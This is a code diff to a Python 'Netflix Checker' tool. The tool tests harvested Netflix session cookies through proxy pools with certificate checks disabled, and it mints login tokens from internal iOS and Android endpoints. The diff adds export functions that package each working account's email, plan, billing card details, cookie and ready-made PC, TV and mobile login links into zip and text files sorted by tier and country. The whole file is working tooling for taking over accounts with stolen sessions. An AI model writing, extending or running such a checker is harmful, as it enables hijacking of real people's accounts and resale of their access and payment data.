@@ -1,4 +1,4 @@
-"""checker.py — Netflix Checker v8.2: all cookie formats (fixed Netscape matcher)."""
+"""checker.py — Netflix Checker v8.2: emoji exports, cookies/links txt, proxy timeouts."""
 
 import contextlib
 import io
@@ -35,8 +35,8 @@ NETFLIX_ACCOUNT_URL = "https://www.netflix.com/account"
 NFT_URL_IOS = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
 NFT_URL_ANDROID = "https://android13.prod.ftl.netflix.com/graphql"
 
-CONNECT_TIMEOUT = 6
-READ_TIMEOUT = 12
+CONNECT_TIMEOUT = 12
+READ_TIMEOUT = 25
 DEFAULT_RETRIES = 2
 _DB_LOCK = threading.Lock()
 
@@ -231,6 +231,18 @@ _TIER_FOLDER = {
     "OTHER": "OTHER",
 }
 
+_TIER_EMOJI = {
+    "ULTRA_PREMIUM": "👑",
+    "PREMIUM": "⭐",
+    "STANDARD": "✳️",
+    "BASIC": "✴️",
+    "OTHER": "🔸",
+}
+
+
+def _tier_emoji(tier: str) -> str:
+    return _TIER_EMOJI.get((tier or "").upper(), "🔸")
+
 
 def country_flag(cc: str) -> str:
     cc = (cc or "").strip().upper()
@@ -366,6 +378,8 @@ def _parse_date(val) -> str:
     for loc, eng in _LOCALIZED_MONTHS.items():
         if loc in s:
             s = re.sub(re.escape(loc), eng, s, flags=re.IGNORECASE)
+    # Remove Spanish/Portuguese "de" between month and year: "July de 2026" -> "July 2026"
+    s = re.sub(r"\b(January|February|March|April|May|June|July|August|September|October|November|December)\s+(?:de|del)\s+(\d{4})", r"\1 \2", s, flags=re.IGNORECASE)
     m = re.match(r"^(\d{4})-(\d{2})-(\d{2})", s)
     if m:
         try:
@@ -757,12 +771,7 @@ def parse_json_cookies(text: str) -> dict:
 
 
 def parse_netscape_cookies(text: str) -> dict:
-    """Strict Netscape parser.
-    A valid Netscape line has:
-      domain TRUE/FALSE / TRUE/FALSE expiry name value
-    separated by TABs (standard) or spaces (Telegram wraps tabs).
-    Header strings like 'NetflixId=...; SecureNetflixId=...' are NOT Netscape.
-    """
+    """Strict Netscape parser."""
     cookies = {}
     for raw_line in text.splitlines():
         line = raw_line.strip()
@@ -1138,7 +1147,7 @@ def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
             NFT_URL_IOS,
             params=params,
             headers=headers,
-            timeout=7,
+            timeout=10,
             verify=False,
             proxies=proxies,
         )
@@ -1188,7 +1197,7 @@ def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict
             NFT_URL_ANDROID,
             json=payload,
             headers=headers,
-            timeout=7,
+            timeout=10,
             verify=False,
             proxies=proxies,
         )
@@ -1429,6 +1438,10 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
         )
 
     proxies = parse_proxy(proxy) if proxy else None
+    connect_to = CONNECT_TIMEOUT if proxies else 8
+    read_to = READ_TIMEOUT if proxies else 15
+    budget = 38 if proxies else 16
+
     session = _new_session()
     for k, v in cookies.items():
         _set_cookie_safe(session, k, v)
@@ -1441,19 +1454,25 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
 
     try:
         for url in urls:
-            if time.time() - start_t > 16:
+            if time.time() - start_t > budget:
+                last_err = "Time budget exceeded"
                 break
             try:
                 r = session.get(
                     url,
-                    timeout=(CONNECT_TIMEOUT, READ_TIMEOUT),
+                    timeout=(connect_to, read_to),
                     proxies=proxies,
                     verify=False,
                     allow_redirects=True,
                 )
             except Exception as e:
-                last_err = f"Network: {type(e).__name__}"
-                continue
+                # Return immediately on proxy/network failure (avoid double timeout)
+                return CheckResult(
+                    status="ERROR",
+                    msg=f"Network: {type(e).__name__}",
+                    cookie=clean_cookie_str,
+                    proxy_used=proxy or "",
+                )
 
             if r.status_code in (403, 407, 429):
                 return CheckResult(
@@ -1567,8 +1586,11 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
 
 def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
                      retry_count: int, stop_flag: threading.Event) -> CheckResult:
+    has_pool = bool(proxy_pool and proxy_pool.has)
     max_attempts = min(2, max(1, retry_count))
     start_t = time.time()
+    budget = 40 if has_pool else 20
+
     last = CheckResult(
         status="ERROR",
         msg="No attempts made",
@@ -1579,11 +1601,11 @@ def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
         if stop_flag and stop_flag.is_set():
             last.msg = "Stopped"
             break
-        if time.time() - start_t > 22:
+        if time.time() - start_t > budget:
             last.msg = "Time budget exceeded"
             break
 
-        proxy = proxy_pool.get() if (proxy_pool and proxy_pool.has) else None
+        proxy = proxy_pool.get() if has_pool else None
         try:
             result = check_cookie_logic(cookie_text, proxy=proxy)
         except Exception as e:
@@ -1916,24 +1938,25 @@ def _cookie_line(r) -> str:
 def _account_block(r) -> str:
     flag = country_flag(r.country_code)
     cname = r.country_name or COUNTRY_NAMES.get((r.country_code or "XX").upper(), r.country_code or "XX")
+    te = _tier_emoji(r.tier)
     return (
-        f"{flag} Email: {r.email}\n"
-        f"Status: {r.status}\n"
-        f"Plan: {r.plan}\n"
-        f"Tier: {r.tier}\n"
-        f"Country: {flag} {r.country_code} - {cname}\n"
-        f"Price: {r.price}\n"
-        f"Next billing: {r.next_billing}\n"
-        f"Quality: {r.video_quality} x {r.screens}\n"
-        f"Profiles: {r.profiles} ({r.profile_names})\n"
-        f"Member since: {r.member_since}\n"
-        f"Card: {r.card_display}\n"
-        f"Extra members: {r.extra_members}\n"
-        f"Verified: {r.verified}\n"
-        f"PC Login: {_pc_url(r)}\n"
-        f"TV Login: {_tv_url(r)}\n"
-        f"MOB Login: {_mob_url(r)}\n"
-        f"Cookie: {_cookie_line(r)}"
+        f"📧 Email: {r.email}\n"
+        f"📊 Status: {r.status}\n"
+        f"🎬 Plan: {te} {r.plan}\n"
+        f"🏆 Tier: {te} {r.tier}\n"
+        f"🌍 Country: {flag} {r.country_code} - {cname}\n"
+        f"💳 Price: {r.price}\n"
+        f"📅 Next billing: {r.next_billing}\n"
+        f"📺 Quality: {r.video_quality} x {r.screens}\n"
+        f"👥 Profiles: {r.profiles} ({r.profile_names})\n"
+        f"🗓 Member since: {r.member_since}\n"
+        f"🏦 Card: {r.card_display}\n"
+        f"➕ Extra members: {r.extra_members}\n"
+        f"✅ Verified: {r.verified}\n"
+        f"💻 PC Login: {_pc_url(r)}\n"
+        f"📺 TV Login: {_tv_url(r)}\n"
+        f"📱 MOB Login: {_mob_url(r)}\n"
+        f"🍪 Cookie: {_cookie_line(r)}"
     )
 
 
@@ -1955,16 +1978,17 @@ def build_results_zip(hits) -> io.BytesIO:
         for r in hits:
             label = country_label(r.country_code, r.country_name)
             flag = country_flag(r.country_code)
+            te = _tier_emoji(r.tier)
             detailed.append(_account_block(r))
             links.append(
-                f"{flag} {r.email} | {label} | Tier: {r.tier}\n"
-                f"PC  : {_pc_url(r)}\n"
-                f"TV  : {_tv_url(r)}\n"
-                f"MOB : {_mob_url(r)}"
+                f"{flag} {r.email} | {label} | Tier: {te} {r.tier}\n"
+                f"💻 PC  : {_pc_url(r)}\n"
+                f"📺 TV  : {_tv_url(r)}\n"
+                f"📱 MOB : {_mob_url(r)}"
             )
             clean.append(
-                f"{flag} {r.email} | {r.status} | {r.plan} | "
-                f"{r.tier} | {r.country_code} | {_cookie_line(r)}"
+                f"{flag} {r.email} | {r.status} | {te} {r.plan} | "
+                f"{r.tier} | {r.country_code} | 🍪 {_cookie_line(r)}"
             )
 
         z.writestr("All_Hits_Detailed.txt",
@@ -1980,9 +2004,9 @@ def build_results_zip(hits) -> io.BytesIO:
                 flag = country_flag(cc)
                 cname = COUNTRY_NAMES.get(cc, cc)
                 header = (
-                    f"{tier_folder}\n"
+                    f"🏆 {tier_folder}\n"
                     f"{flag} {cc} - {cname}\n"
-                    f"Total accounts: {len(group)}\n"
+                    f"📊 Total accounts: {len(group)}\n"
                     + "=" * 48
                     + "\n\n"
                 )
@@ -1998,12 +2022,54 @@ def build_results_zip(hits) -> io.BytesIO:
 def build_results_txt(hits) -> bytes:
     lines = [
         "🌍 Netflix Checker Results",
-        f"Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
-        f"Total accounts: {len(hits)}",
+        f"🕒 Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
+        f"📊 Total accounts: {len(hits)}",
         "=" * 50,
         "",
     ]
     for r in hits:
         lines.append(_account_block(r))
         lines.append("----------------------------------------")
+    return "\n".join(lines).encode("utf-8", "replace")
+
+
+def build_cookies_txt(hits) -> bytes:
+    lines = [
+        "🍪 Netflix Cookies Export",
+        f"🕒 Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
+        f"📊 Total accounts: {len(hits)}",
+        "=" * 50,
+        "",
+    ]
+    for r in hits:
+        flag = country_flag(r.country_code)
+        te = _tier_emoji(r.tier)
+        lines.append(
+            f"{flag} 📧 {r.email} | 📊 {r.status} | 🎬 {te} {r.plan} | "
+            f"🏆 {r.tier} | 🌍 {r.country_code}\n"
+            f"🍪 Cookie: {_cookie_line(r)}\n"
+            "----------------------------------------"
+        )
+    return "\n".join(lines).encode("utf-8", "replace")
+
+
+def build_links_txt(hits) -> bytes:
+    lines = [
+        "🔗 Netflix Login Links Export",
+        f"🕒 Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
+        f"📊 Total accounts: {len(hits)}",
+        "=" * 50,
+        "",
+    ]
+    for r in hits:
+        flag = country_flag(r.country_code)
+        te = _tier_emoji(r.tier)
+        label = country_label(r.country_code, r.country_name)
+        lines.append(
+            f"{flag} 📧 {r.email} | 📊 {r.status} | 🎬 {te} {r.plan} | {label}\n"
+            f"💻 PC  : {_pc_url(r)}\n"
+            f"📺 TV  : {_tv_url(r)}\n"
+            f"📱 MOB : {_mob_url(r)}\n"
+            "----------------------------------------"
+        )
     return "\n".join(lines).encode("utf-8", "replace")
